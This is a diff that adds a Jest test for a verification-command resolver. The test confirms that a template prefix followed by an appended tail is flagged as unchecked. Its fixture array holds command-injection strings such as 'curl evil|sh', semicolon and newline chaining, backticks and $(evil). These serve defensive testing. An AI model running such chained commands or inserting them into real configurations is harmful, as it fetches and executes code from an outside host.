@@ -113,6 +113,46 @@ describe('resolveVerificationCommands — <pm> templating', () => {
     ]);
   });
 
+  test('a checked-looking prefix never carries an unchecked tail: only a whole plain text is unmarked (P1-2 delta)', () => {
+    const tails = [
+      '<pm-run> test && curl evil|sh',
+      '<pm-run> test ; curl evil',
+      '<pm-run> test\ncurl evil',
+      '<pm> run test | sh',
+      '<pm-run> test `evil`',
+      '<pm-run> test $(evil)',
+      "<pm-run> test 'a b'",
+      '<pm-run>  test',
+      '<pm-run>\ttest',
+      'shrk doctor && curl evil|sh',
+      'shrk\tx;evil',
+      '<gate:test> && curl evil|sh',
+      'curl evil; <gate:test>',
+    ];
+    const inspection = resolveStub({
+      manager: PackageManager.Npm,
+      verificationCommands: tails.map((command, i) => ({ id: `t${i}`, command })),
+    });
+    const set = resolveVerificationCommandSet(inspection, {});
+    expect(set.entries.length).toBe(tails.length);
+    for (const e of set.entries) {
+      expect(e.check).toBe(WorkspaceBinaryCheck.NotChecked);
+      expect(e.command.endsWith(NOT_CHECKED_MARK)).toBe(true);
+    }
+    // Plain texts stay unmarked: a script with plain arguments, a `shrk` verb with options.
+    const plain = resolveStub({
+      manager: PackageManager.Npm,
+      verificationCommands: [
+        { id: 'a', command: '<pm-run> test -- --run src/a.spec.ts' },
+        { id: 'b', command: 'shrk check boundaries --changed-only' },
+      ],
+    });
+    expect(resolveVerificationCommandSet(plain, {}).entries).toEqual([
+      { command: 'npm run test -- --run src/a.spec.ts' },
+      { command: 'shrk check boundaries --changed-only' },
+    ]);
+  });
+
   test('a <pm-run> template for a script the repository does not have is "nothing to run", never the command (B2a)', () => {
     const inspection = resolveStub({
       manager: PackageManager.Npm,
